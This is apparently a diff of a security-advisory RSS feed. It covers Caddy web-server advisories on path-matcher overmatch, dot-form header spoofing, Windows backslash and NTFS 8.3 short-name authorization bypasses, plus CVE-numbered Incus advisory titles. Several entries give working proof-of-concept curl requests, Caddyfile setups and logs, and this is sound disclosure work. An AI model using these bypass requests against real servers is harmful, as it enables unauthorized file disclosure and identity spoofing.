+2026/08/10 04:04:37.326	info	http.log.access	handled request	{"request": {"remote_ip": "127.0.0.1", "remote_port": "44036", "client_ip": "127.0.0.1", "proto": "HTTP/1.1", "method": "GET", "host": "127.0.0.1:9080", "uri": "/public/document-secret", "headers": {"Accept": ["*/*"], "Authorization": ["Basic Y2FkZHktdGVzdC11c2VyOkNhZGR5UGF0aE1hdGNoZXJUZXN0UGFzc3dvcmQyMDI2IQ=="], "User-Agent": ["curl/8.20.0"]}}, "bytes_read": 0, "user_id": "caddy-test-user", "duration": 0.946648684, "size": 57, "status": 200, "resp_headers": {"Server": ["Caddy"], "Vary": ["Accept-Encoding"], "Etag": ["\"dkkyl81qpts01l\""], "Content-Type": [], "Last-Modified": ["Mon, 10 Aug 2026 03:54:58 GMT"], "Accept-Ranges": ["bytes"], "Content-Length": ["57"]}}&#13;
+2026/08/10 04:04:37.390	debug	http.handlers.file_server	sanitized path join	{"site_root": "/root/CVE/caddy-path-overmatch-test/site", "fs": "", "request_path": "/public/document-secret", "result": "/root/CVE/caddy-path-overmatch-test/site/public/document-secret"}&#13;
+2026/08/10 04:04:37.390	debug	http.handlers.file_server	opening file	{"filename": "/root/CVE/caddy-path-overmatch-test/site/public/document-secret"}&#13;
+2026/08/10 04:04:37.390	info	http.log.access	handled request	{"request": {"remote_ip": "127.0.0.1", "remote_port": "44046", "client_ip": "127.0.0.1", "proto": "HTTP/1.1", "method": "GET", "host": "127.0.0.1:9080", "uri": "/public%2Fdocument-secret", "headers": {"User-Agent": ["curl/8.20.0"], "Accept": ["*/*"]}}, "bytes_read": 0, "user_id": "", "duration": 0.00064848, "size": 57, "status": 200, "resp_headers": {"Content-Type": [], "Last-Modified": ["Mon, 10 Aug 2026 03:54:58 GMT"], "Accept-Ranges": ["bytes"], "Content-Length": ["57"], "Server": ["Caddy"], "Vary": ["Accept-Encoding"], "Etag": ["\"dkkyl81qpts01l\""]}}&#13;
+^C2026/08/10 04:04:47.355	info	shutting down	{"signal": "SIGINT"}&#13;
+2026/08/10 04:04:47.355	warn	exiting; byeee!! 👋	{"signal": "SIGINT"}&#13;
+2026/08/10 04:04:47.355	debug	events	event	{"name": "stopping", "id": "7ef3f3db-6bc4-4755-829c-41238a75202a", "origin": "", "data": null}&#13;
+2026/08/10 04:04:47.355	info	http	servers shutting down with eternal grace period&#13;
+2026/08/10 04:04:47.356	info	admin	stopped previous server	{"address": "127.0.0.1:2999"}&#13;
+2026/08/10 04:04:47.356	info	shutdown complete	{"signal": "SIGINT", "exit_code": 0}&#13;
+```&#13;
+&#13;
+The authenticated request log identifies `user_id` as `caddy-test-user`. The exploit log has an empty `user_id`, no `Authorization` header, and the same `size` and `Etag`. Its preceding debug lines show Caddy opening the protected file.&#13;
+&#13;
+## Step 6: Stop and clean up&#13;
+&#13;
+Press Ctrl-C in terminal A, then remove only the controlled test directory and test binary:&#13;
+&#13;
+```sh&#13;
+rm -rf /root/CVE/caddy-path-overmatch-test /root/CVE/bin/caddy&#13;
+```&#13;
+&#13;
+I stopped the validation server with SIGINT. The observed shutdown exit code was `0`. A subsequent local socket check showed only its header and no listeners on ports 9080 or 2999:&#13;
+&#13;
+```text&#13;
+State Recv-Q Send-Q Local Address:Port Peer Address:PortProcess&#13;
+```&#13;
+&#13;
+## Expected behavior, actual behavior, and proof&#13;
+&#13;
+Expected behavior: `/public%2fdocument` matches exactly, while the longer `/public%2fdocument-secret` does not match because the configured pattern has no `*`. The longer request should enter the fallback `basic_auth` handler and return `401 Unauthorized` without credentials.&#13;
+&#13;
+Actual behavior: v2.11.4 truncates the comparison when the pattern ends, treats `/public%2fdocument-secret` as a match for `/public%2fdocument`, and enters the public file handler. It returns `200 OK` and the complete protected marker without credentials.&#13;
+&#13;
+Proof: the ordinary unauthenticated protected path returned `401`; the authenticated control returned `PROTECTED_TEST_FILE_7f1cb21d-65de-43af-8a95-31d1f7098ea8`; and the crafted unauthenticated request returned the identical marker and `Etag: "dkkyl81qpts01l"`. The debug log independently records no authenticated user for the exploit and shows the file server opening `/root/CVE/caddy-path-overmatch-test/site/public/document-secret`.&#13;
+&#13;
+## Disclosure&#13;
+&#13;
+If confirmed, could you please create a GitHub Security Advisory and request a CVE? I am happy to validate a patch and coordinate disclosure.</description>
+      <guid isPermaLink="false">GHSA-88g7-23pf-hgq3</guid>
+      <category>MEDIUM</category>
+      <category>caddyserver/caddy</category>
+      <pubDate>Thu, 24 Dec 2026 09:45:27 +0000</pubDate>
+    </item>
+    <item>
+      <title>[HIGH] caddyserver/caddy — Dot-form request headers bypass Caddy's underscore header filter, enabling CGI/FastCGI/PHP $_SERVER key spoofing</title>
+      <link>https://github.com/caddyserver/caddy/security/advisories/GHSA-mwj6-mfrc-8vvq</link>
+      <description>CWE-287, CWE-290, CWE-444
+
+Affected:
+- go/github.com/caddyserver/caddy/v2 &lt;= 2.11.4 (patched: 2.11.5)
+
+---
+
+### Summary
+
+GHSA-f59h-q822-g45g fixed a bypass where an attacker sent an underscore-named header alias (`Remote_User`) that survived Caddy's filtering and `forward_auth copy_headers` deletion, then collided with the legitimate hyphenated header (`Remote-User`) once a CGI/FastCGI backend folded `-` to `_`. The fix Caddy shipped drops any incoming header whose name contains `_`.
+
+That filter only checks for `_`. It does not check for `.`, which is an equally legal RFC 7230 token character. PHP additionally folds `.` (and space) to `_` when registering `$_SERVER` keys (`php_register_variable_ex`), the same way CGI/FastCGI folds `-` to `_`. So a dotted alias survives Caddy's filter untouched and collides with the same backend variable:
+
+```text
+Remote-User   -&gt; HTTP_REMOTE_USER
+Remote_User   -&gt; HTTP_REMOTE_USER   (blocked by the existing underscore filter)
+Remote.User   -&gt; HTTP_REMOTE_USER   (NOT blocked -- this report)
+```
+
+This closes the dot side of the same bypass class as GHSA-f59h-q822-g45g, for the same `forward_auth copy_headers` path and for any `php_fastcgi`/PHP-FPM backend behind Caddy.
+
+This report and its root-cause analysis (PHP's `.`-to-`_` folding colliding with Caddy's CGI-header defenses) is the Caddy-side counterpart of @iliaal's FrankenPHP advisory GHSA-49wc-4hcv-v58q, which documents the identical collision through FrankenPHP's `phpheaders.GetUnCommonHeader` + `php_register_variable_safe` path and explicitly calls out that "Caddy's server-layer filter drops `_` but not `.`" as the shared root cause. Credit for identifying this class of collision belongs to @iliaal; this advisory tracks the Caddy-side fix.
+
+### Details
+
+The underscore-only filter:
+
+- `modules/caddyhttp/server.go:607` (comment describing the filter)
+- `modules/caddyhttp/server.go:615` -- `strings.ContainsRune(k, '_')`, default-drop path
+- `modules/caddyhttp/server.go:625` -- `strings.ContainsRune(k, '_')`, allowlist path
+
+neither branch checks for `.`, so `req.Header["Remote.User"]` (set via raw map access, as an attacker would on the wire) passes through untouched.
+
+Caddy's own FastCGI transport then normalizes only `-` to `_`:
+
+- `modules/caddyhttp/reverseproxy/fastcgi/fastcgi.go:510` -- `strings.NewReplacer("-", "_")`
+
+leaving the dot untouched at the transport layer too. PHP-FPM (or FrankenPHP) is what folds the remaining `.` to `_` when the header is registered into `$_SERVER`, at which point it collides with the trusted hyphenated header.
+
+This is exploitable through the exact same `forward_auth copy_headers` path as GHSA-f59h-q822-g45g: `copy_headers` deletes the exact client-supplied field name before copying the trusted value, so deleting `Remote-User` does not delete a client-supplied `Remote.User`.
+
+### PoC
+
+Reproduces with the same harness as GHSA-f59h-q822-g45g (`forward_auth copy_headers Remote-User` in front of `php_fastcgi`), substituting the attacker header:
+
+```text
+curl --noproxy '*' -H 'Remote.User: attacker' http://127.0.0.1:9082/index.php
+```
+
+returns `HTTP_REMOTE_USER=attacker` from the PHP backend even though the `forward_auth` gateway never set `Remote-User` to that value, because `Remote.User` was never dropped by Caddy and PHP folds `.` to `_` when populating `$_SERVER`.
+
+### Impact
+
+Same impact class as GHSA-f59h-q822-g45g: any Caddy deployment using `forward_auth` + `copy_headers` for identity/authorization headers in front of a PHP/CGI/FastCGI backend (most commonly `php_fastcgi` to PHP-FPM, or FrankenPHP) can have those headers spoofed via the dot-form alias. It also affects any application reading `X-Forwarded-For`, `X-Forwarded-Proto`, `X-Real-IP`, or similar via `$_SERVER['HTTP_...']` without Caddy's `trusted_proxies` validating the derived value, since the dot alias reaches PHP as an equally tainted `HTTP_*` variable.
+
+### Fix
+
+Extend the server-layer filter to also drop (or allowlist) headers containing `.`, symmetric to the existing underscore handling, including a new `expected_dot_headers` allowlist directive mirroring `expected_underscore_headers`, and explicit handling for header names containing both `_` and `.` (only an exact allowlist entry is honored there; a prefix glob's free-form suffix can't be vetted for an embedded second separator).
+</description>
+      <guid isPermaLink="false">GHSA-mwj6-mfrc-8vvq</guid>
+      <category>HIGH</category>
+      <category>caddyserver/caddy</category>
+      <pubDate>Thu, 24 Dec 2026 09:45:26 +0000</pubDate>
+    </item>
+    <item>
+      <title>[HIGH] caddyserver/caddy — Windows path-authz bypass via backslash in the path_regexp matcher (MatchPathRE)</title>
+      <link>https://github.com/caddyserver/caddy/security/advisories/GHSA-c293-7rw2-3gwv</link>
+      <description>CVSS 7.5 (CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N)
+
+Affected:
+- go/github.com/caddyserver/caddy/v2 &lt;= 2.11.4 (patched: 2.11.5)
+
+---
+
+## Summary&#13;
+The fix for CVE-2026-52844 / GHSA-qrp7-cvwr-j2c6 (commit 217a78582465e33498276aff83d9aaeb63a2f88a, PR #7763) added Windows backslash normalization to the `path` matcher (MatchPath) but NOT to the sibling regex matcher MatchPathRE (the `path_regexp` directive). On Windows, a route guard written with `path_regexp ^/private/` can still be bypassed by `GET /private\secret.txt`, exactly as the original CVE bypassed the `path` matcher -- a path-scoped authorization/deny bypass leading to protected-file disclosure via file_server.&#13;
+&#13;
+## AI/LLM&#13;
+-Source/diff analysis and the writing of the report: Opus 4.8/Claude Code&#13;
+-Proof of concept: Non-AI&#13;
+## Prerequisites&#13;
+- Caddy running on Windows, serving files via file_server.&#13;
+- A route guard expressed with the `path_regexp` matcher (or the CEL `expression path_regexp('^/...')` form), e.g. an auth/deny handler scoped by `path_regexp`.&#13;
+&#13;
+## Affected versions&#13;
+- caddyserver/caddy -- GA v2.11.4 and origin/master HEAD 13a4c3f43c79ca04064457ab9cf95b376c294141 (git describe = v2.11.4-25-g13a4c3f4). Patched: v2.11.5.&#13;
+- Lineage: CVE-2026-27585 -&gt; CVE-2026-52844 / GHSA-qrp7-cvwr-j2c6.&#13;
+&#13;
+## Background (original CVE and its fix)&#13;
+On Windows the OS treats `\` as a path separator (and ignores trailing dots/spaces), so file_server resolves `/private\secret.txt` to the file `private\secret.txt`. The fix (PR #7763) added, inside MatchPath.MatchWithError (modules/caddyhttp/matchers.go), Windows-gated normalization: `ReplaceAll(reqPath, "\\", "/")` (:443) + `TrimRight(reqPath, ". ")` (:444) + a `windowsEscapedPathSeparatorRepl` replacer for the percent-escaped branch (:482-484).&#13;
+&#13;
+## Root cause -- the incomplete fix (MatchPathRE left out)&#13;
+MatchPathRE.MatchWithError (modules/caddyhttp/matchers.go:714) is, in full:&#13;
+&#13;
+```go&#13;
+repl := r.Context().Value(caddy.ReplacerCtxKey).(*caddy.Replacer)&#13;
+// Clean the path, merges doubled slashes, etc.&#13;
+cleanedPath := cleanPath(r.URL.Path)            // :720&#13;
+return m.MatchRegexp.Match(cleanedPath, repl), nil&#13;
+```&#13;
+&#13;
+cleanPath (modules/caddyhttp/caddyhttp.go:302) is just `path.Clean(...)`, which is forward-slash-only: it does not treat `\` as a separator and performs no backslash normalization. So `/private\secret.txt` survives cleanPath unchanged, the regex `^/private/` never matches, the guard is skipped, and file_server serves the file (because Windows itself splits on `\`).&#13;
+&#13;
+Diff -- MatchPath (fixed) vs MatchPathRE (unfixed):&#13;
+- Backslash -&gt; "/" : MatchPath YES (:443) | MatchPathRE NO&#13;
+- Trailing ". " trim : MatchPath YES (:444) | MatchPathRE NO&#13;
+- percent-escaped backslash : MatchPath YES (:482-484) | MatchPathRE NO&#13;
+- backslash/GOOS refs inside the method : MatchPath 6 | MatchPathRE 0&#13;
+&#13;
+## Fix-status proof&#13;
+- `git show 217a7858 --stat` -&gt; only modules/caddyhttp/matchers.go (+ matchers_test.go); all diff hunks are inside MatchPath.MatchWithError plus the new windowsEscapedPathSeparatorRepl var; ZERO references to MatchPathRE / MatchRegexp / cleanPath.&#13;
+- grep for backslash/Windows handling inside MatchPathRE.MatchWithError (lines 714-760) -&gt; 0 matches on v2.11.4 AND master HEAD 13a4c3f4 (positive control: the same grep inside MatchPath.MatchWithError -&gt; 6 matches).&#13;
+- No global backslash sanitizer in modules/caddyhttp/server.go. Normalization is per-matcher; only MatchPath received it.&#13;
+&#13;
+## Steps to reproduce&#13;
+1. On Windows, run Caddy with a guard like:&#13;
+   ```&#13;
+   @protected path_regexp ^/private/&#13;
+   handle @protected { respond "Forbidden" 403 }&#13;
+   handle { file_server }&#13;
+   ```&#13;
+2. `GET /private/secret.txt` -&gt; blocked (403), as expected.&#13;
+3. `GET /private\secret.txt` -&gt; the regex `^/private/` does not match (backslash never normalized) -&gt; the guard handler is skipped -&gt; file_server serves `private\secret.txt`. Authorization bypass / protected-file disclosure.&#13;
+&#13;
+## Impact&#13;
+Path-scoped authorization/deny bypass -&gt; protected-file disclosure (CWE-41 / CWE-863). Windows-only. Same class and end-impact as the base CVE-2026-52844, on the matcher it did not cover.&#13;
+&#13;
+## Proof of concept (genuine-code, lab-only)&#13;
+A Go test calls the real exported methods MatchPath.MatchWithError and MatchPathRE.MatchWithError with one *http.Request whose URL.Path = `/private\secret.txt` (no mocking of the logic under test). Independently re-run, Go 1.26.4, repo HEAD 13a4c3f4, cache disabled:&#13;
+&#13;
+```&#13;
+--- PASS: TestPoC_BackslashMatcherAsymmetry&#13;
+- Raw GET /private\secret.txt: MatchPathRE{^/private/} -&gt; false (no normalization anywhere -&gt; guard SKIPPED = bypass)&#13;
+- Windows code path (input pre-normalized to /private/secret.txt, modeling MatchPath's ReplaceAll): MatchPath -&gt; true (guard FIRES); MatchPathRE -&gt; would fire iff it normalized - it never does&#13;
+- The regex ^/private/ is correct; the sole cause of the path_regexp bypass is the missing normalization line&#13;
+```&#13;
+&#13;
+## Honest scope (Windows-only -- load-bearing)&#13;
+MatchPath's normalization is GOOS=="windows"-gated, and the end-to-end file_server disclosure depends on the Windows OS treating `\` as a path separator. There is no bypass on Linux/macOS. This report proves the matcher-layer asymmetry on any host; the end-to-end file disclosure is inherited from the accepted base CVE-2026-27585/52844 (Windows). A live Windows file_server repro would close this caveat with an observed disclosure.&#13;
+&#13;
+## Suggested fix&#13;
+Apply to MatchPathRE.MatchWithError the same Windows backslash normalization (and trailing dot/space trim) that PR #7763 added to MatchPath:&#13;
+&#13;
+```go&#13;
+func (m MatchPathRE) MatchWithError(r *http.Request) (bool, error) {&#13;
+    repl := r.Context().Value(caddy.ReplacerCtxKey).(*caddy.Replacer)&#13;
+&#13;
+    reqPath := r.URL.Path&#13;
+    if runtime.GOOS == "windows" { // CVE-2026-52844, same as MatchPath&#13;
+        reqPath = strings.ReplaceAll(reqPath, "\\", "/")&#13;
+        reqPath = strings.TrimRight(reqPath, ". ")&#13;
+    }&#13;
+&#13;
+    cleanedPath := cleanPath(reqPath)&#13;
+    return m.MatchRegexp.Match(cleanedPath, repl), nil&#13;
+}&#13;
+```&#13;
+&#13;
+`runtime` and `strings` are already imported in this file. Preferred (defense-in-depth): move the normalization into the shared cleanPath() (caddyhttp.go:302, GOOS-gated) so every current and future path matcher consuming cleanPath is covered by one change -- verify no caller depends on cleanPath preserving backslashes. Add a regression test asserting MatchPathRE{`^/private/`} matches `GET /private\secret.txt` under Windows. Also audit the CEL `expression path_regexp(...)` form (matchers.go:731+, same MatchRegexp.Match sink) and the trailing dot/space case for MatchPathRE.&#13;
+&#13;
+## References&#13;
+- CVE-2026-52844 / GHSA-qrp7-cvwr-j2c6 (original fix; PR #7763; commit 217a78582465e33498276aff83d9aaeb63a2f88a)&#13;
+- Lineage: CVE-2026-27585&#13;
+- Affected files: modules/caddyhttp/matchers.go (MatchPathRE.MatchWithError :714), modules/caddyhttp/caddyhttp.go (cleanPath :302); fixed reference pattern: MatchPath.MatchWithError&#13;
+&#13;
+## Disclosure&#13;
+Coordinated disclosure. Analysis was performed locally on the open-source Caddy code; no third-party systems were accessed. No public details or PoC until a patch ships.&#13;
+Reporter: Ta Duc Thien, Duc Anh Nguyen (@gladiator9797)&#13;
+</description>
+      <guid isPermaLink="false">GHSA-c293-7rw2-3gwv</guid>
+      <category>HIGH</category>
+      <category>caddyserver/caddy</category>
+      <pubDate>Thu, 24 Dec 2026 09:45:24 +0000</pubDate>
+    </item>
+    <item>
+      <title>[MEDIUM] caddyserver/caddy — Windows file_server path authorization bypass via NTFS 8.3 short directory name</title>
+      <link>https://github.com/caddyserver/caddy/security/advisories/GHSA-jq3r-fm75-36v3</link>
+      <description>CWE-22, CWE-200
+
+Affected:
+- go/github.com/caddyserver/caddy/v2 &lt;= 2.11.4 (patched: 2.11.5)
+
+---
+
+Summary
+
+This report was prepared with AI assistance under human review. On Windows, Caddy's file_server can bypass path-based authorization when a protected directory is requested by its NTFS 8.3 short name. Caddy has an explicit Windows short-name rejection check, but the check only rejects requests when the final path component is 12 characters or shorter. If the 8.3 short name is in a parent component and the requested file name is longer than 12 characters, the request skips the protected route and file_server serves the protected file.
+
+Impact
+
+Sites running Caddy on Windows that protect a long directory path with a Caddy path matcher and then serve the same tree with file_server can disclose protected files when 8.3 short names are enabled on the volume. This is a sibling path-normalization bypass to the recent Windows file_server path authorization issues: the matcher evaluates the requested URL path, while the Windows filesystem resolves a different alias to the protected directory.
+
+Reproduction
+
+I reproduced this on Windows with Caddy v2.11.4 and with current master. Use a Windows volume that creates 8.3 short names. In my test, `dir /x` showed this alias:
+
+```text
+VERYLO~1     verylongprivatedirectory
+```
+
+Create this file:
+
+```text
+C:\Temp\caddy-t27\site\verylongprivatedirectory\longsecretfilename.txt
+```
+
+with contents:
+
+```text
+LONG_SECRET_T27
+```
+
+Run Caddy on Windows with this minimal Caddyfile:
+
+```caddyfile
+{
+    admin off
+    auto_https off
+    http_port 9087
+    https_port 9447
+}
+:9087 {
+    handle /verylongprivatedirectory/* {
+        respond "blocked-long" 403
+    }
+    root * C:\Temp\caddy-t27\site
+    file_server
+}
+```
+
+Denied control:
+
+```text
+curl.exe -i --path-as-is http://127.0.0.1:9087/verylongprivatedirectory/longsecretfilename.txt
+```
+
+This returns `403 Forbidden` with body `blocked-long`.
+
+Bypass requests:
+
+```text
+curl.exe -i --path-as-is http://127.0.0.1:9087/VERYLO~1/longsecretfilename.txt
+curl.exe -i --path-as-is http://127.0.0.1:9087/verylo~1/longsecretfilename.txt
+```
+
+Both return `200 OK` with body `LONG_SECRET_T27`.
+
+PoC Evidence
+
+Current master built as a Windows binary reported:
+
+```text
+13a4c3f43c79ca04064457ab9cf95b376c294141 (22 Jun 26 16:25 UTC)
+```
+
+Observed current-master Windows runtime results:
+
+```text
+/verylongprivatedirectory/longsecretfilename.txt -&gt; HTTP/1.1 403 Forbidden, body blocked-long
+/VERYLO~1/longsecretfilename.txt                 -&gt; HTTP/1.1 200 OK, body LONG_SECRET_T27
+/verylo~1/longsecretfilename.txt                 -&gt; HTTP/1.1 200 OK, body LONG_SECRET_T27
+```
+
+The same bypass reproduced on a Windows binary built from the v2.11.4 tag.
+
+Root Cause / Technical Details
+
+`modules/caddyhttp/fileserver/staticfiles.go` tries to reject Windows 8.3 short-name requests before serving files:
+
+```go
+trimmedPath := strings.TrimRight(r.URL.Path, ". ") // Windows ignores trailing dots and spaces, sigh
+if len(path.Base(trimmedPath)) &lt;= 12 &amp;&amp; strings.Contains(trimmedPath, "~") {
+    return caddyhttp.Error(http.StatusBadRequest, fmt.Errorf("illegal short name"))
+}
+```
+
+The length check is applied only to `path.Base(trimmedPath)`, but `strings.Contains(trimmedPath, "~")` is applied to the whole request path. This rejects many short-name requests where the final component itself is short, but it misses short-name aliases in parent components when the final file name is longer than 12 characters.
+
+For `/VERYLO~1/longsecretfilename.txt`, the final component is `longsecretfilename.txt`, so `len(path.Base(trimmedPath)) &lt;= 12` is false. The request is not rejected. The path matcher protecting `/verylongprivatedirectory/*` does not match `/VERYLO~1/longsecretfilename.txt`, but the later Windows filesystem access resolves `VERYLO~1` to `verylongprivatedirectory` and serves the protected file.
+
+Remediation
+
+Reject 8.3 short-name syntax per path component, not only based on the final component. For example, after trimming Windows-ignored trailing dots and spaces, split the URL path into components and reject any component that matches a short-name alias pattern such as a tilde followed by one or more digits in an 8.3-shaped component. This should be applied before file_server opens the path, and route matching should avoid treating Windows filesystem aliases as distinct authorization paths.
+</description>
+      <guid isPermaLink="false">GHSA-jq3r-fm75-36v3</guid>
+      <category>MEDIUM</category>
+      <category>caddyserver/caddy</category>
+      <pubDate>Thu, 24 Dec 2026 09:45:23 +0000</pubDate>
+    </item>
     <item>
       <title>[MEDIUM] containerd/containerd — containerd: excessive resource consumption when pulling an image with repetitive manifests (CVE-2026-156994)</title>
       <link>https://github.com/containerd/containerd/security/advisories/GHSA-pg7v-24wh-2qrv</link>
@@ -2442,9 +3907,9 @@ Disable the Django gettext extraction add-on for repositories whose contributors
       <pubDate>Fri, 04 Dec 2026 18:35:58 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Restricted clients can make QEMU read arbitrary host files through SMBIOS type 11 keys</title>
+      <title>[HIGH] lxc/incus — Restricted clients can make QEMU read arbitrary host files through SMBIOS type 11 keys (CVE-2026-150316)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-wxrh-h92w-7p77</link>
-      <description>CVSS 7.7 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:N/A:N) · CWE-88
+      <description>CVE-2026-150316 · CVSS 7.7 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:N/A:N) · CWE-88
 
 Affected:
 - go/github.com/lxc/incus/v6/cmd/incusd &gt;= v6.0.0, &lt; v6.0.8 (patched: &gt;= v6.0.8)
@@ -2462,9 +3927,9 @@ Only the 6.0 LTS branch is affected. Incus 7.x passes SMBIOS type 11 entries by 
       <pubDate>Fri, 27 Nov 2026 00:22:15 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Line breaks in instance configuration inject liblxc directives and run host commands</title>
+      <title>[CRITICAL] lxc/incus — Line breaks in instance configuration inject liblxc directives and run host commands (CVE-2026-150315)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-58vc-fxv9-grp7</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-74
+      <description>CVE-2026-150315 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-74
 
 Affected:
 - go/github.com/lxc/incus/v6/cmd/incusd &gt;= v6.0.0, &lt; v6.0.8 (patched: &gt;= v6.0.8)
@@ -2482,9 +3947,9 @@ Only the 6.0 LTS branch is affected. GHSA-3wxw-5gh2-j2x2 covered this class of i
       <pubDate>Fri, 27 Nov 2026 00:22:04 +0000</pubDate>
     </item>
     <item>
-      <title>[CRITICAL] lxc/incus — Restricted project users can read and write host devices through the file transfer API</title>
+      <title>[CRITICAL] lxc/incus — Restricted project users can read and write host devices through the file transfer API (CVE-2026-150320)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-xw8w-vwh3-9w5v</link>
-      <description>CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-250, CWE-668
+      <description>CVE-2026-150320 · CVSS 9.9 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:H/I:H/A:H) · CWE-250, CWE-668
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2535,9 +4000,9 @@ from images that were not built by a trusted party.
       <pubDate>Fri, 27 Nov 2026 00:21:22 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — NBD commands expose volume and VM disks to every local user through an unauthenticated loopback listener</title>
+      <title>[HIGH] lxc/incus — NBD commands expose volume and VM disks to every local user through an unauthenticated loopback listener (CVE-2026-150323)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-wm96-rxh7-f5w2</link>
-      <description>CVSS 7.9 (CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:C/C:H/I:H/A:N) · CWE-306, CWE-668
+      <description>CVE-2026-150323 · CVSS 7.9 (CVSS:3.1/AV:L/AC:L/PR:L/UI:R/S:C/C:H/I:H/A:N) · CWE-306, CWE-668
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incus &gt;= v7.0.0, &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2588,9 +4053,9 @@ Nikolaj Postnikov (@Awis13)
       <pubDate>Fri, 27 Nov 2026 00:21:21 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Arbitrary file write during recursive file pull on case-insensitive file systems</title>
+      <title>[HIGH] lxc/incus — Arbitrary file write during recursive file pull on case-insensitive file systems (CVE-2026-150325)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-whqq-3g5w-5p5w</link>
-      <description>CVSS 7.7 (CVSS:3.1/AV:N/AC:H/PR:L/UI:R/S:C/C:H/I:H/A:N) · CWE-59, CWE-178
+      <description>CVE-2026-150325 · CVSS 7.7 (CVSS:3.1/AV:N/AC:H/PR:L/UI:R/S:C/C:H/I:H/A:N) · CWE-59, CWE-178
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incus &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2647,9 +4112,9 @@ Nikolaj Postnikov (@Awis13)
       <pubDate>Fri, 27 Nov 2026 00:21:20 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Container TPM resource manager node can refer to another TPM</title>
+      <title>[HIGH] lxc/incus — Container TPM resource manager node can refer to another TPM (CVE-2026-150344)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-wgg4-rrw6-c64w</link>
-      <description>CVSS 8.4 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:L) · CWE-682
+      <description>CVE-2026-150344 · CVSS 8.4 (CVSS:3.1/AV:N/AC:H/PR:L/UI:N/S:C/C:H/I:H/A:L) · CWE-682
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2692,9 +4157,9 @@ or remove host and other TPM devices from systems where they can.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:19 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Restricted clients can crash, exhaust or stall the Incus daemon</title>
+      <title>[MEDIUM] lxc/incus — Restricted clients can crash, exhaust or stall the Incus daemon (CVE-2026-150328)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-v855-hxm9-5pwg</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400
+      <description>CVE-2026-150328 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2786,9 +4251,9 @@ Discovered by Anthropic's OSS Scanner, as vulnerabilities ANT-2026-00F1G8MK, ANT
       <pubDate>Fri, 27 Nov 2026 00:21:17 +0000</pubDate>
     </item>
     <item>
-      <title>[MEDIUM] lxc/incus — Migration peers can force unbounded memory allocation on the receiving daemon</title>
+      <title>[MEDIUM] lxc/incus — Migration peers can force unbounded memory allocation on the receiving daemon (CVE-2026-150345)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-r69q-f272-2qmr</link>
-      <description>CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400
+      <description>CVE-2026-150345 · CVSS 6.5 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H) · CWE-400
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2824,9 +4289,9 @@ None beyond restricting who may start migrations.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:16 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Restricted projects can inject QEMU configuration through a virtual machine disk device path</title>
+      <title>[HIGH] lxc/incus — Restricted projects can inject QEMU configuration through a virtual machine disk device path (CVE-2026-150347)</title>
       <link>https://github.com/lxc/incus/security/advisories/GHSA-r69f-pwfc-cwrr</link>
-      <description>CVSS 7.4 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:L) · CWE-74
+      <description>CVE-2026-150347 · CVSS 7.4 (CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:C/C:L/I:L/A:L) · CWE-74
 
 Affected:
 - go/github.com/lxc/incus/v7/cmd/incusd &lt; v7.7.0 (patched: &gt;= v7.7.0)
@@ -2869,9 +4334,9 @@ projects whose users you would trust with `raw.qemu`.</description>
       <pubDate>Fri, 27 Nov 2026 00:21:14 +0000</pubDate>
     </item>
     <item>
-      <title>[HIGH] lxc/incus — Local users can gain root on the host through transfer sockets, instance directories and disk staging mounts</title>
+      <title>[HIGH] lxc/incus — Local users can gain root on the host through transfer sockets, instance directories and disk staging mounts (CVE-2026-150337)</title>
